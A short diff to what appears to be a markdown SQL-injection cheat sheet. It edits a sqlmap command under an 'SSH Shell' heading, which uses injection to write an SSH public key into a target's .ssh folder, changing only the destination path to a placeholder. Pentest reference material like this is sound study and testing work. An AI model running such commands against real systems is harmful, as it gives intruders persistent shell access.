@@ -81,7 +81,7 @@ sqlmap -r 1.txt -dbms MySQL -second-order "http://<IP/domain>/joomla/administrat
 * SSH Shell:
 
     ```ps1
-    sqlmap -u "http://example.com/?id=1" -p id --file-write=/root/.ssh/id_rsa.pub --file-destination=/home/user/.ssh/
+    sqlmap -u "http://example.com/?id=1" -p id --file-write=/root/.ssh/id_rsa.pub --file-destination=<WORKDIR>/.ssh/
     ```
 
 ## Crawl And Auto-Exploit
